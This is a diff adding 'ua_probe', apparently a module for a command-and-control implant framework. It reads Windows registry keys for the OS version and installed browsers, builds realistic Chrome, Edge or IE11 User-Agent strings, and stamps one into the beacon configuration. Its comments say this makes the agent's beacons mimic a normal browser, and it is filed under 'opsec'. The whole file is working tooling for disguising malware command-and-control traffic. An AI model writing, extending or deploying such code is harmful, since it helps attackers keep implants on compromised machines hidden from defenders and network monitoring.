@@ -1,0 +1,117 @@
+# ua_probe.cube - enumerate the local browser user-agents and stamp one on
+# the beacon (C2/UA config key, read by the agent at every HTTP/HTTPS beacon).
+#
+# Zero-fork: registry reads via advapi32 RegGetValueA only.
+#
+# Sources probed (HKLM):
+#   - SOFTWARE\Microsoft\Windows NT\CurrentVersion\CurrentVersion  (NT x.y)
+#   - SOFTWARE\Microsoft\Windows NT\CurrentVersion\ProductName
+#   - SOFTWARE\Microsoft\Internet Explorer\SvcVersion / Version  (IE 11)
+#   - SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\chrome.exe (presence)
+#   - SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\msedge.exe (presence)
+#
+# Candidates are printed (one ___JSON___ line each) and the primary one is
+# written to config C2/UA unless set=no. A baked agent that reads C2/UA then
+# sends "User-Agent: <ua>" with every beacon, mimicking a normal browser.
+#
+# META name: ua_probe
+# META desc: list local browsers, build realistic user-agents, stamp the beacon
+# META platform: windows
+# META pack: opsec
+# META arg: set "write the primary UA to the beacon config (C2/UA)" default=yes choices=yes,no
+# META arg: ua "use this explicit UA instead of the built candidates"
+
+#import reg
+
+up_path = ""        # current registry path
+
+
+def _up_has_key(subkey):
+    # a key with a default value OR a bare key: both exist (reg lib)
+    if reg.read_str(reg.HKLM, subkey, "") != "":
+        return 1
+    return reg.key_exists(reg.HKLM, subkey)
+
+
+def main():
+    config.set("POLY", "FFI", 1)
+
+    u_set = "yes"
+    u_ua = ""
+    u_i = 0
+    u_n = args.count()
+    while u_i < u_n:
+        u_a = args.get(u_i)
+        if text.startswith(u_a, "set="):
+            u_set = text.replace(u_a, "set=", "")
+        if text.startswith(u_a, "ua="):
+            u_ua = text.replace(u_a, "ua=", "")
+        u_i = u_i + 1
+
+    u_nt = reg.read_str(reg.HKLM, "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion",
+                       "CurrentVersion")
+    if u_nt == "":
+        u_nt = "10.0"
+    u_prod = reg.read_str(reg.HKLM, "SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion",
+                         "ProductName")
+    u_ie = reg.read_str(reg.HKLM, "SOFTWARE\\Microsoft\\Internet Explorer", "SvcVersion")
+    if u_ie == "":
+        u_ie = reg.read_str(reg.HKLM, "SOFTWARE\\Microsoft\\Internet Explorer", "Version")
+    u_has_chrome = _up_has_key(
+        "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\chrome.exe")
+    u_has_edge = _up_has_key(
+        "SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\msedge.exe")
+
+    print("[ua_probe] local OS registry:")
+    print("  ProductName = ", u_prod)
+    print("  CurrentVersion = ", u_nt)
+    print("  IE SvcVersion = ", u_ie)
+    print("  chrome =", u_has_chrome, "  edge =", u_has_edge)
+
+    # Candidate 1: modern Chromium UA matching the installed browser family
+    # (versions kept at a plausible current-major; exact build numbers are
+    # not fingerprintable from the registry anyway).
+    u_prefix = "Mozilla/5.0 (Windows NT " + u_nt + "; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) "
+
+    u_cand1 = ""
+    if u_has_edge == 1:
+        u_cand1 = u_prefix + "Chrome/131.0.0.0 Safari/537.36 Edg/131.0.2903.86"
+    if u_cand1 == "":
+        if u_has_chrome == 1:
+            u_cand1 = u_prefix + "Chrome/131.0.0.0 Safari/537.36"
+    # Candidate 2: legacy IE11 (real IE version from the registry)
+    u_cand2 = ""
+    if u_ie != "":
+        u_cand2 = "Mozilla/5.0 (Windows NT " + u_nt + "; WOW64; Trident/7.0; rv:11.0) like Gecko"
+
+    # Fallback when nothing is installed that we can see
+    if u_cand1 == "":
+        if u_cand2 == "":
+            u_cand1 = u_prefix + "Chrome/131.0.0.0 Safari/537.36"
+
+    u_js = "___JSON___{\"type\":\"ua\",\"ie\":\"" + u_ie + "\",\"nt\":\""
+    u_js = u_js + u_nt + "\",\"chrome\":" + str(u_has_chrome)
+    u_js = u_js + ",\"edge\":" + str(u_has_edge) + ",\"candidates\":["
+    u_sep = ""
+    if u_cand1 != "":
+        u_js = u_js + "\"" + u_cand1 + "\""
+        u_sep = ", "
+    if u_cand2 != "":
+        u_js = u_js + u_sep + "\"" + u_cand2 + "\""
+    u_js = u_js + "]}"
+    print(u_js)
+
+    u_pick = u_ua
+    if u_pick == "":
+        u_pick = u_cand1
+    print("[ua_probe] primary UA:")
+    print("  ", u_pick)
+    if u_set == "yes":
+        config.set("C2", "UA", u_pick)
+        print("[ua_probe] beacon User-Agent stamped into C2/UA (hot config)")
+    else:
+        print("[ua_probe] set=no: config untouched")
+    return 0
+
+
+main()
